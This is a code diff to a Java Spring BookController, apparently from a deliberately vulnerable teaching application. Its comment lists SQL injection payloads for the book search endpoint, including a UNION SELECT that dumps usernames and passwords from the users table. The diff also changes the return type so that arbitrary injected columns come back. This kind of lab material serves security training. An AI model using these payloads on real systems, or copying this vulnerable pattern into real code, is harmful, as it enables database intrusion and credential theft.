@@ -67,10 +67,9 @@ public class BookController {
      *     URL encoded: ?title=%27%20OR%20%271%27%3D%271
      *
      *  2. DUMP USERS AND PASSWORDS:
-     *     GET /api/books/search?title=' UNION SELECT id,username,password,
-     *         email,true FROM users--
+     *     GET /api/books/search?title=' UNION SELECT id,username,password,email,true FROM users--
      *     URL encoded: ?title=%27%20UNION%20SELECT%20id%2Cusername%2C
-     *         password%2Cemail%2Ctrue%20FROM%20users--
+     *         password%2Cemail%2Ctrue%20FROM%20users--%20
      *
      *  3. ENUMERATE TABLES:
      *     GET /api/books/search?title=' UNION SELECT 1,TABLE_NAME,
@@ -79,7 +78,7 @@ public class BookController {
      * ========================================================================
      */
     @GetMapping("/search")
-    public List<Book> searchBooks(@RequestParam String title) {
+    public List<Map<String, Object>> searchBooks(@RequestParam String title) {
         // WARNING: Calls VULNERABLE method in BookService
         return bookService.searchByTitle(title);
     }
